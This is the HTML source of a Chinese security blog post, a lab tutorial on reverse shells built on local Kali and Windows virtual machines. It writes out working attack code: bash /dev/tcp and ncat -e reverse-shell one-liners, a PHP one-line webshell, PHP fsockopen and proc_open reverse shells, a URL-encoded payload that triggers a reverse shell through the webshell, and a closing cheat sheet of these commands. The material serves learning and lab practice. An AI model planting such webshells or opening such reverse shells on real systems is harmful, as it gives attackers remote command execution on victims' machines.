@@ -1,0 +1,482 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+<meta name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0, minimum-scale=1.0">
+<meta http-equiv="X-UA-Compatible" content="ie=edge">
+
+    <meta name="author" content="John Doe">
+
+
+
+
+
+<title>反弹Shell从原理到全链路实战 | 菜菜のblog</title>
+
+
+
+    <link rel="icon" href="/favicon.ico">
+
+
+
+
+    <!-- stylesheets list from _config.yml -->
+    
+    <link rel="stylesheet" href="/css/style.css">
+    
+
+
+
+    <!-- scripts list from _config.yml -->
+    
+    <script src="/js/script.js"></script>
+    
+    <script src="/js/tocbot.min.js"></script>
+    
+
+
+
+    
+    
+        
+    
+
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+
+<body>
+    <script>
+        // this function is used to check current theme before page loaded.
+        (() => {
+            const pagebody = document.getElementsByTagName('body')[0]
+
+            function setTheme(status) {
+
+                if (status === 'dark') {
+                    window.sessionStorage.theme = 'dark'
+                    pagebody.classList.add('dark-theme');
+
+                } else if (status === 'light') {
+                    window.sessionStorage.theme = 'light'
+                    pagebody.classList.remove('dark-theme');
+                }
+            };
+
+            setTheme(window.sessionStorage.theme)
+        })();
+    </script>
+
+    <div class="wrapper">
+        <header>
+    <nav class="navbar">
+        <div class="container">
+            <div class="navbar-header header-logo"><a href="/">saisi&#39;s Blog</a></div>
+            <div class="menu navbar-right">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+                
+                <input id="switch_default" type="checkbox" class="switch_default">
+                <label for="switch_default" class="toggleBtn"></label>
+            </div>
+        </div>
+    </nav>
+
+    
+    <nav class="navbar-mobile" id="nav-mobile">
+        <div class="container">
+            <div class="navbar-header">
+                <div>
+                    <a href="/">saisi&#39;s Blog</a><a id="mobile-toggle-theme">·&nbsp;Light</a>
+                </div>
+                <div class="menu-toggle" onclick="mobileBtn()">
+                    <svg class="menu-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" d="M4.5 17.27q-.213 0-.356-.145T4 16.768t.144-.356t.356-.143h15q.213 0 .356.144q.144.144.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.144T4 11.999t.144-.356t.356-.143h15q.213 0 .356.144t.144.357t-.144.356t-.356.143zm0-4.77q-.213 0-.356-.143Q4 7.443 4 7.23t.144-.356t.356-.143h15q.213 0 .356.144T20 7.23t-.144.356t-.356.144z"/></svg>
+                    <svg class="close-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><!-- Icon from Material Symbols Light by Google - https://github.com/google/material-design-icons/blob/master/LICENSE --><path fill="currentColor" d="m12 12.708l-5.246 5.246q-.14.14-.344.15t-.364-.15t-.16-.354t.16-.354L11.292 12L6.046 6.754q-.14-.14-.15-.344t.15-.364t.354-.16t.354.16L12 11.292l5.246-5.246q.14-.14.345-.15q.203-.01.363.15t.16.354t-.16.354L12.708 12l5.246 5.246q.14.14.15.345q.01.203-.15.363t-.354.16t-.354-.16z"/></svg>
+                </div>
+            </div>
+            <div class="menu" id="mobile-menu">
+                
+                <a class="menu-item" href="/archives">Posts</a>
+                
+                <a class="menu-item" href="/category">Categories</a>
+                
+                <a class="menu-item" href="/tag">Tags</a>
+                
+                <a class="menu-item" href="/about">About</a>
+                
+            </div>
+        </div>
+    </nav>
+
+</header>
+<script>
+    var mobileBtn = function f() {
+        var toggleMenu = document.getElementsByClassName("menu-toggle")[0];
+        var mobileMenu = document.getElementById("mobile-menu");
+        if (toggleMenu.classList.contains("active")) {
+            toggleMenu.classList.remove("active")
+            mobileMenu.classList.remove("active")
+        } else {
+            toggleMenu.classList.add("active")
+            mobileMenu.classList.add("active")
+        }
+    }
+</script>
+            <div class="main">
+                <div class="container">
+    
+    
+        <div class="post-toc">
+    <div class="tocbot-list">
+    </div>
+    <div class="tocbot-list-menu">
+        <a class="tocbot-toc-expand" onclick="expand_toc()">Expand all</a>
+        <a onclick="go_top()">Back to top</a>
+        <a onclick="go_bottom()">Go to bottom</a>
+    </div>
+</div>
+
+<script>
+    var tocbot_timer;
+    var DEPTH_MAX = 6; // 为 6 时展开所有
+    var tocbot_default_config = {
+        tocSelector: '.tocbot-list',
+        contentSelector: '.post-content',
+        headingSelector: 'h1, h2, h3, h4, h5',
+        orderedList: false,
+        scrollSmooth: true,
+        onClick: extend_click,
+    };
+
+    function extend_click() {
+        clearTimeout(tocbot_timer);
+        tocbot_timer = setTimeout(function() {
+            tocbot.refresh(obj_merge(tocbot_default_config, {
+                hasInnerContainers: true
+            }));
+        }, 420); // 这个值是由 tocbot 源码里定义的 scrollSmoothDuration 得来的
+    }
+
+    document.ready(function() {
+        tocbot.init(obj_merge(tocbot_default_config, {
+            collapseDepth: 1
+        }));
+    });
+
+    function expand_toc() {
+        var b = document.querySelector('.tocbot-toc-expand');
+        var expanded = b.getAttribute('data-expanded');
+        expanded ? b.removeAttribute('data-expanded') : b.setAttribute('data-expanded', true);
+        tocbot.refresh(obj_merge(tocbot_default_config, {
+            collapseDepth: expanded ? 1 : DEPTH_MAX
+        }));
+        b.innerText = expanded ? 'Expand all' : 'Collapse all';
+    }
+
+    function go_top() {
+        window.scrollTo(0, 0);
+    }
+
+    function go_bottom() {
+        window.scrollTo(0, document.body.scrollHeight);
+    }
+
+    function obj_merge(target, source) {
+        for (var item in source) {
+            if (source.hasOwnProperty(item)) {
+                target[item] = source[item];
+            }
+        }
+        return target;
+    }
+</script>
+    
+
+    
+    <article class="post-wrap">
+        <header class="post-header">
+            <h1 class="post-title">反弹Shell从原理到全链路实战</h1>
+            
+                <div class="post-meta">
+                    
+                        Author: <a itemprop="author" rel="author" href="/">John Doe</a>
+                    
+
+                    
+                        <span class="post-time">
+                        Date: <a href="#">November 29, 2026&nbsp;&nbsp;20:30:00</a>
+                        </span>
+                    
+                    
+                        <span class="post-category">
+                    Category:
+                            
+                                <a href="/categories/Web%E5%AE%89%E5%85%A8/">Web安全</a>
+                            
+                        </span>
+                    
+                </div>
+            
+        </header>
+
+        <div class="post-content">
+            <h1 id="反弹Shell从原理到全链路实战"><a href="#反弹Shell从原理到全链路实战" class="headerlink" title="反弹Shell从原理到全链路实战"></a>反弹Shell从原理到全链路实战</h1><blockquote>
+<p>三个递进实验：①单机自打自（理解机制）→ ②跨机反弹（Windows↔Kali）→ ③webshell激活反弹（真实攻击全链路）。<br>所有坑均为亲手踩过的实锤：zsh 不认 &#x2F;dev&#x2F;tcp、fd 3 玄学、CRLF 回车坑、无 TTY 缺陷。</p>
+</blockquote>
+<hr>
+<h1 id="一、原理篇"><a href="#一、原理篇" class="headerlink" title="一、原理篇"></a>一、原理篇</h1><h2 id="1-1-正向-vs-反向"><a href="#1-1-正向-vs-反向" class="headerlink" title="1.1 正向 vs 反向"></a>1.1 正向 vs 反向</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">正向（bind shell）：我连过去拿shell      —— 防火墙通常拦入站，难</span><br><span class="line">反向（reverse shell）：目标主动连我送shell —— 防火墙通常不拦出站，易</span><br></pre></td></tr></table></figure>
+
+<p>“反弹”的实战意义：目标机出站自由、入站死守时，让它<strong>打电话回家</strong>。</p>
+<h2 id="1-2-反弹的本质：把-shell-的三条流焊到一条-TCP-连接上"><a href="#1-2-反弹的本质：把-shell-的三条流焊到一条-TCP-连接上" class="headerlink" title="1.2 反弹的本质：把 shell 的三条流焊到一条 TCP 连接上"></a>1.2 反弹的本质：把 shell 的三条流焊到一条 TCP 连接上</h2><p>任何 shell（bash&#x2F;sh&#x2F;cmd）都有三条流：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">0 = stdin  （耳朵：读命令）</span><br><span class="line">1 = stdout （嘴：吐结果）</span><br><span class="line">2 = stderr （嘴2：吐报错）</span><br></pre></td></tr></table></figure>
+
+<p>反弹 &#x3D; 让这三条流全部改道，接到一条通往攻击者的 TCP 连接上：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">┌──────────────────────┐                ┌──────────────────┐</span><br><span class="line">│ 攻击机                │                │ 受害机             │</span><br><span class="line">│ nc -lvnp 4444 (监听)  │ ◄────TCP────  │ bash ──三条流全焊── │</span><br><span class="line">└──────────────────────┘                └──────────────────┘</span><br><span class="line">攻击机键盘 → 连接 → 受害shell的耳朵</span><br><span class="line">受害shell的嘴 → 连接 → 攻击机屏幕</span><br></pre></td></tr></table></figure>
+
+<p>之后攻击者的终端 &#x3D; 受害 shell 的”肉身终端”。<strong>拿shell分三级</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">webshell（HTTP传命令，受限）→ 反弹shell（交互式但无TTY）→ 升级TTY（全功能）</span><br></pre></td></tr></table></figure>
+
+<h2 id="1-3-三个武器家族（谁来焊流）"><a href="#1-3-三个武器家族（谁来焊流）" class="headerlink" title="1.3 三个武器家族（谁来焊流）"></a>1.3 三个武器家族（谁来焊流）</h2><table>
+<thead>
+<tr>
+<th>家族</th>
+<th>代表写法</th>
+<th>特点</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>手工焊</td>
+<td><code>bash -i &gt;&amp; /dev/tcp/IP/端口 0&gt;&amp;1</code></td>
+<td><code>/dev/tcp</code> 是 <strong>bash 独有魔法</strong>（把TCP连接伪装成文件路径）；zsh&#x2F;dash 都不认 → 必须套 <code>bash -c &#39;...&#39;</code></td>
+</tr>
+<tr>
+<td>工具焊</td>
+<td><code>ncat IP 端口 -e cmd.exe</code></td>
+<td>ncat 的 <code>-e</code> 直接把程序挂上连接；<strong>Windows 反弹首选</strong></td>
+</tr>
+<tr>
+<td>语言焊</td>
+<td>PHP <code>fsockopen()</code> + fd 重定向</td>
+<td>任何语言有”连TCP+起子进程”就能拼；⚠️ 有 fd 编号玄学（见实验三）</td>
+</tr>
+</tbody></table>
+<hr>
+<h1 id="二、实验环境"><a href="#二、实验环境" class="headerlink" title="二、实验环境"></a>二、实验环境</h1><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">Windows 11 主机（VMware Workstation）+ Kali Linux 虚拟机（NAT 模式）</span><br><span class="line"></span><br><span class="line">VMnet8 网段 192.168.57.0/24 全家福：</span><br><span class="line">  .1     Windows主机（VMnet8网卡，网关兼物业）</span><br><span class="line">  .2     NAT设备（VMware传达室，虚拟机上网出口）</span><br><span class="line">  .129   Kali（DHCP租约）</span><br><span class="line">  .255   广播地址（ARP大喇叭）</span><br></pre></td></tr></table></figure>
+
+<hr>
+<h1 id="三、实验一：单机自打自（Kali-双终端，理解机制）"><a href="#三、实验一：单机自打自（Kali-双终端，理解机制）" class="headerlink" title="三、实验一：单机自打自（Kali 双终端，理解机制）"></a>三、实验一：单机自打自（Kali 双终端，理解机制）</h1><p><strong>Step 1 终端A（攻击者）挂监听</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">nc -lvnp 4444</span><br><span class="line"><span class="comment"># -l监听 -v显示连接事件 -n不做DNS反查 -p端口</span></span><br><span class="line"><span class="comment"># 光标卡住 = 正常（等连接，不是死机）</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>Step 2 终端B（受害者）发起反弹</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">bash -c <span class="string">&#x27;bash -i &gt;&amp; /dev/tcp/127.0.0.1/4444 0&gt;&amp;1&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>⚠️ <strong>坑1：Kali 默认 shell 是 zsh，不认 &#x2F;dev&#x2F;tcp</strong>——直接裸敲会被外层 zsh 解析报 <code>no such file or directory</code>。<code>bash -c &#39;...&#39;</code> &#x3D; 快递箱原理：单引号内整条交给 bash 解释。这是”每层解析器只认自己的方言”的第三次应用（PHP引号→shell引号→zsh&#x2F;bash）。</p>
+<p><strong>Step 3 验证成功的四个实锤</strong>（单机实验两边长得一样，必须制造可观察差异）：</p>
+<table>
+<thead>
+<tr>
+<th>实锤</th>
+<th>方法</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>目录差异</td>
+<td>反弹shell里 <code>pwd</code> 返回 B 终端所在目录（A 在 ~，B 在 ~&#x2F;桌面）</td>
+</tr>
+<tr>
+<td>双回显</td>
+<td>每条命令显示两遍（本地tty echo + bash以为自己连着终端又回显一份）&#x3D; 无TTY的信号灯</td>
+</tr>
+<tr>
+<td>shell 名</td>
+<td><code>echo $0</code> 返回 bash（本地是 zsh）</td>
+</tr>
+<tr>
+<td>进程族谱</td>
+<td>第三终端 <code>ps auxf | grep -E &#39;bash|nc&#39;</code>：zsh→bash -c→bash -i 和 zsh→nc 两棵树一条网线</td>
+</tr>
+</tbody></table>
+<p><strong>掐断验证</strong>：反弹 shell 里 Ctrl+C → 两个终端同时复活回 zsh（真连接的铁证）。</p>
+<p><strong>Step 4 体验无 TTY 的三坑</strong></p>
+<ul>
+<li>Tab 补全死（Tab 被当普通字节发过网线）</li>
+<li><code>su -</code> 报 <code>must be run from a terminal</code></li>
+<li>Ctrl+C 直接掐断连接（信号穿透）</li>
+</ul>
+<p>病根：<strong>连接没有 TTY</strong>（真终端驱动，管回显&#x2F;行编辑&#x2F;补全&#x2F;信号）。</p>
+<p><strong>Step 5 升级 TTY</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 -c <span class="string">&#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<p>pty &#x3D; 伪终端（软件模拟的真终端驱动）。挂上后 bash 以为自己连着真键盘屏幕，Tab&#x2F;su&#x2F;Ctrl+C 全复活，而 pty 另一头仍接网线——<strong>遥控不变，体验升满</strong>。</p>
+<hr>
+<h1 id="四、实验二：跨机反弹（Windows-交出-cmd-exe，Kali-收）"><a href="#四、实验二：跨机反弹（Windows-交出-cmd-exe，Kali-收）" class="headerlink" title="四、实验二：跨机反弹（Windows 交出 cmd.exe，Kali 收）"></a>四、实验二：跨机反弹（Windows 交出 cmd.exe，Kali 收）</h1><p>Kali 挂监听（同上），Windows 主机执行：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">D:\CTFTools\ncat.cmd <span class="number">192.168</span>.<span class="number">57.129</span> <span class="number">4444</span> <span class="literal">-e</span> cmd.exe</span><br></pre></td></tr></table></figure>
+
+<p>要点：</p>
+<ul>
+<li>connect 行报来者户口：<code>from 192.168.57.1</code>（主机）</li>
+<li>Kali 里收到 Windows 提示符 <code>C:\Users\Administrator&gt;</code></li>
+<li><strong>遥控要说对方方言</strong>：<code>dir</code>&#x2F;<code>type</code>&#x2F;<code>whoami</code>（cmd 听不懂 <code>ls</code>）</li>
+<li>第一发 ping 超时 &#x3D; ARP 冷启动（广播问 MAC 的一来一回）</li>
+</ul>
+<hr>
+<h1 id="五、实验三：webshell-激活反弹（真实攻击全链路）★"><a href="#五、实验三：webshell-激活反弹（真实攻击全链路）★" class="headerlink" title="五、实验三：webshell 激活反弹（真实攻击全链路）★"></a>五、实验三：webshell 激活反弹（真实攻击全链路）★</h1><h2 id="5-1-模拟”木马已注入”"><a href="#5-1-模拟”木马已注入”" class="headerlink" title="5.1 模拟”木马已注入”"></a>5.1 模拟”木马已注入”</h2><p>Kali 里搭一个 30 秒靶场：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">mkdir</span> ~/webshell &amp;&amp; <span class="built_in">cd</span> ~/webshell</span><br><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;&lt;?php system($_GET[&quot;a&quot;]); ?&gt;&#x27;</span> &gt; shell.php</span><br><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;&lt;?php $sock = fsockopen(&quot;192.168.57.1&quot;, 4444); exec(&quot;sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3&quot;); ?&gt;&#x27;</span> &gt; rev.php</span><br><span class="line">php -S 0.0.0.0:8000        <span class="comment"># PHP内建服务器，开发调试神器</span></span><br></pre></td></tr></table></figure>
+
+<p>Windows 浏览器验证木马活着：<code>http://192.168.57.129:8000/shell.php?a=whoami</code></p>
+<h2 id="5-2-踩坑实录：fd-3-玄学（本次最大收获）"><a href="#5-2-踩坑实录：fd-3-玄学（本次最大收获）" class="headerlink" title="5.2 踩坑实录：fd 3 玄学（本次最大收获）"></a>5.2 踩坑实录：fd 3 玄学（本次最大收获）</h2><p><strong>现象</strong>：访问 rev.php，ncat 收到 <code>Connection from 192.168.57.129</code>（fsockopen 拨号成功！）但连接秒断、shell 没来。</p>
+<p><strong>原理</strong>：<code>exec(&quot;sh -i &lt;&amp;3 &gt;&amp;3 2&gt;&amp;3&quot;)</code> 赌 fsockopen 的 socket 占据 <strong>fd 3</strong>。fd 分配规则是”最小可用整数”——传统 php-fpm 下进程 fd 少，常赌赢；<strong>php -S 环境进程早开了一堆 fd，3 号另有其主</strong>，sh 被焊到错误口上，秒退。</p>
+<p><strong>眼见为实</strong>（fdspy.php 把 fd 表拍出来）：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> <span class="variable">$sock</span> = <span class="title function_ invoke__">fsockopen</span>(<span class="string">&quot;192.168.57.1&quot;</span>, <span class="number">4444</span>);</span><br><span class="line"><span class="keyword">foreach</span> (<span class="title function_ invoke__">glob</span>(<span class="string">&quot;/proc/self/fd/*&quot;</span>) <span class="keyword">as</span> <span class="variable">$f</span>) <span class="keyword">echo</span> <span class="variable">$f</span> . <span class="string">&quot; -&gt; &quot;</span> . <span class="title function_ invoke__">readlink</span>(<span class="variable">$f</span>) . <span class="string">&quot;\n&quot;</span>; <span class="meta">?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>实测输出（php -S 环境）：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">fd 3 -&gt; /memfd:opcache_lock    ← 3号是OPcache锁文件！（不是socket）</span><br><span class="line">fd 4 -&gt; socket:...(监听8000)</span><br><span class="line">fd 7 -&gt; socket:...(fsockopen的连接在这！)</span><br></pre></td></tr></table></figure>
+
+<p><code>/proc/self/fd</code> &#x3D; Linux 把进程 fd 表可视化成目录，每项是软链接。</p>
+<p><strong>修正版（现场验证用）</strong>：<code>exec(&quot;sh -i &lt;&amp;7 &gt;&amp;7 2&gt;&amp;7&quot;)</code> —— 能中，但本质从”赌3”变”赌7”，换环境照样翻车。</p>
+<p><strong>正解是不赌编号</strong>（proc_open 描述符表，直接指定 socket 为子进程的 0&#x2F;1&#x2F;2）：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span> <span class="variable">$sock</span> = <span class="title function_ invoke__">fsockopen</span>(<span class="string">&quot;192.168.57.1&quot;</span>, <span class="number">4444</span>);</span><br><span class="line"><span class="variable">$spec</span> = <span class="keyword">array</span>(<span class="number">0</span>=&gt;<span class="variable">$sock</span>, <span class="number">1</span>=&gt;<span class="variable">$sock</span>, <span class="number">2</span>=&gt;<span class="variable">$sock</span>);</span><br><span class="line"><span class="title function_ invoke__">proc_open</span>(<span class="string">&quot;/bin/sh -i&quot;</span>, <span class="variable">$spec</span>, <span class="variable">$pipes</span>);</span><br><span class="line"><span class="keyword">while</span>(!<span class="title function_ invoke__">feof</span>(<span class="variable">$sock</span>)) <span class="title function_ invoke__">sleep</span>(<span class="number">1</span>);   <span class="comment">// 保活：脚本退出socket就关</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>最快可用版（缝合）</strong>：复用 shell.php 传反弹命令，绕开 fd 问题：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">http://192.168.57.129:8000/shell.php?a=bash%20-c%20%22bash%20-i%20%3E%26/dev/tcp/192.168.57.1/4444%200%3E%261%22</span><br></pre></td></tr></table></figure>
+
+<p>⚠️ URL 编码必须做：空格 <code>%20</code>、引号 <code>%22</code>、<code>&gt;</code> 是 <code>%3E</code>、<strong><code>&amp;</code> 必须 <code>%26</code></strong>（不编码会被当查询串分隔符拦腰截断 payload）。</p>
+<p><strong>激活的本质</strong>：木马静静躺在服务器上没人执行它，<strong>一条 URL 让 PHP 解析器执行它</strong>——和 ctf.show 里访问 <code>/upload/index.php</code> 给 .user.ini 点火同一原理。</p>
+<h2 id="5-3-踩坑实录：CRLF-回车坑（Windows-攻击机专属）"><a href="#5-3-踩坑实录：CRLF-回车坑（Windows-攻击机专属）" class="headerlink" title="5.3 踩坑实录：CRLF 回车坑（Windows 攻击机专属）"></a>5.3 踩坑实录：CRLF 回车坑（Windows 攻击机专属）</h2><p>拿到 <code>$</code> 提示符后敲 <code>ls</code> 报 <code>: not found</code>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">Windows回车 = \r\n 两个字节 → Unix shell 只认 \n</span><br><span class="line">多余的 \r 粘在命令名尾部 → 找的命令叫 &quot;ls\r&quot; → not found</span><br><span class="line">报错显示时 \r 把光标拉回行首，把命令名&quot;擦掉&quot;，所以只见 &quot;: not found&quot;</span><br></pre></td></tr></table></figure>
+
+<p><strong>救急招：行尾加 <code> #</code></strong>——<code>#</code> 到行尾全被当注释扔掉，\r 被一起吞：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">whoami #</span><br><span class="line">python3 -c &#x27;import pty;pty.spawn(&quot;/bin/bash&quot;)&#x27; #</span><br></pre></td></tr></table></figure>
+
+<p><strong>根治招：pty 升级</strong>——termios 行规程自动把输入的 <code>\r</code> 转 <code>\n</code>，之后正常回车随便按。</p>
+<p>注：Ctrl+J（发干净\n）理论可行，但 Windows console 层经常吞控制字符，不可靠。</p>
+<h2 id="5-4-ncat-的单连接坑"><a href="#5-4-ncat-的单连接坑" class="headerlink" title="5.4 ncat 的单连接坑"></a>5.4 ncat 的单连接坑</h2><p><code>ncat -lvnp 4444</code> 默认<strong>单连接模式</strong>：连接一断 ncat 自己退出。反复实验加 <code>-k</code>（keep-open）：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">D:\CTFTools\ncat.cmd <span class="literal">-lvnp</span> <span class="number">4444</span> <span class="literal">-k</span></span><br></pre></td></tr></table></figure>
+
+<h2 id="5-5-全链路图（真实攻击的最后一公里）"><a href="#5-5-全链路图（真实攻击的最后一公里）" class="headerlink" title="5.5 全链路图（真实攻击的最后一公里）"></a>5.5 全链路图（真实攻击的最后一公里）</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">①文件上传漏洞 → webshell 落地（shell.php）</span><br><span class="line">②浏览器访问 webshell 确认命令执行（?a=whoami）</span><br><span class="line">③攻击机挂监听（ncat -lvnp 4444）</span><br><span class="line">④一条 URL 激活反弹（bash -c /dev/tcp 或 rev.php）</span><br><span class="line">⑤攻击机收到交互式 shell → pty 升级 → 干活</span><br></pre></td></tr></table></figure>
+
+<hr>
+<h1 id="六、武器库速查"><a href="#六、武器库速查" class="headerlink" title="六、武器库速查"></a>六、武器库速查</h1><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># Linux 受害机反弹（bash 手工焊，zsh/dash 环境要套 bash -c）</span></span><br><span class="line">bash -c <span class="string">&#x27;bash -i &gt;&amp; /dev/tcp/攻击IP/4444 0&gt;&amp;1&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># Windows 受害机反弹（ncat 工具焊）</span></span><br><span class="line">ncat 攻击IP 4444 -e cmd.exe</span><br><span class="line"></span><br><span class="line"><span class="comment"># PHP 语言焊（fd 有玄学，proc_open 版才稳）</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 监听端（攻击机）</span></span><br><span class="line">nc -lvnp 4444          <span class="comment"># Linux</span></span><br><span class="line">ncat -lvnp 4444 -k     <span class="comment"># Windows（-k 允许多次连接）</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># TTY 升级（拿到裸 shell 后第一件事）</span></span><br><span class="line">python3 -c <span class="string">&#x27;import pty;pty.spawn(&quot;/bin/bash&quot;)&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># Windows 攻击机遥控 Linux shell 的 CRLF 救急</span></span><br><span class="line">命令 + <span class="string">&quot; #&quot;</span>     ← 行尾井号吸收 \r</span><br></pre></td></tr></table></figure>
+
+<hr>
+<h1 id="七、附：VMware-网络排障支线（本实验被迫学会的）"><a href="#七、附：VMware-网络排障支线（本实验被迫学会的）" class="headerlink" title="七、附：VMware 网络排障支线（本实验被迫学会的）"></a>七、附：VMware 网络排障支线（本实验被迫学会的）</h1><p>症状与病根对照：</p>
+<table>
+<thead>
+<tr>
+<th>症状</th>
+<th>病根</th>
+<th>修法</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>VMnet8 显示 169.254.x.x</td>
+<td>APIPA（DHCP没理它，自编占位地址）；静态配置丢失</td>
+<td>手动配回静态 192.168.57.1&#x2F;24</td>
+</tr>
+<tr>
+<td>服务卡 StopPending</td>
+<td>VMnetuserif 是<strong>内核驱动</strong>，虚拟机开着时被引用，卸载挂起</td>
+<td>关虚拟机→服务停透→重启服务；终极&#x3D;重启电脑</td>
+</tr>
+<tr>
+<td>eth0 NO-CARRIER</td>
+<td>虚拟网线被拔（设置里”已连接”没勾&#x2F;丢了）</td>
+<td>设置里重新勾选（要点确定）</td>
+</tr>
+</tbody></table>
+<p>VMware 虚拟网络 &#x3D; 三服务（VMnetuserif驱动 + VMnetDHCP + VMNAT）+ 一块主机侧网卡（VMnet8）。排查顺序：查服务→查网卡→查IP→分段ping。</p>
+<hr>
+<h1 id="八、收获锚点"><a href="#八、收获锚点" class="headerlink" title="八、收获锚点"></a>八、收获锚点</h1><ul>
+<li><strong>三层解析器模型</strong>贯穿全程：PHP引号→shell引号→zsh&#x2F;bash，每层只认自己的方言（<code>bash -c</code> 快递箱是万能封装）</li>
+<li><strong>经典 payload 有环境依赖</strong>：fd 3 玄学证明”网上抄的一句话”必须理解原理才敢用——<code>/proc/self/fd</code> 是验证 fd 表的照妖镜</li>
+<li><strong>制造可观察差异</strong>：单机实验分不清谁是谁时，用提示符&#x2F;目录&#x2F;进程树&#x2F;掐断反应四连验尸</li>
+<li><strong>每个坑都有死法指纹</strong>：连接闪断&#x3D;焊错口（fd玄学）；<code>: not found</code>&#x3D;CRLF；双回显&#x3D;无TTY；<code>must be run from terminal</code>&#x3D;缺pty</li>
+<li>从死法反推死因的验尸方法论，与 web 上传系列的黑盒探针法一脉相承</li>
+</ul>
+
+        </div>
+
+        
+            <section class="post-copyright">
+                
+                    <p class="copyright-item">
+                        <span>Author:</span>
+                        <span>John Doe</span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>Permalink:</span>
+                        <span><a href="https://cai-cai-jun.github.io/2026/11/29/%E5%8F%8D%E5%BC%B9Shell%E4%BB%8E%E5%8E%9F%E7%90%86%E5%88%B0%E5%85%A8%E9%93%BE%E8%B7%AF%E5%AE%9E%E6%88%98/">https://cai-cai-jun.github.io/2026/11/29/%E5%8F%8D%E5%BC%B9Shell%E4%BB%8E%E5%8E%9F%E7%90%86%E5%88%B0%E5%85%A8%E9%93%BE%E8%B7%AF%E5%AE%9E%E6%88%98/</a></span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>License:</span>
+                        <span>Copyright (c) 2019 <a target="_blank" rel="noopener" href="http://creativecommons.org/licenses/by-nc/4.0/">CC-BY-NC-4.0</a> LICENSE</span>
+                    </p>
+                
+                
+                     <p class="copyright-item">
+                         <span>Slogan:</span>
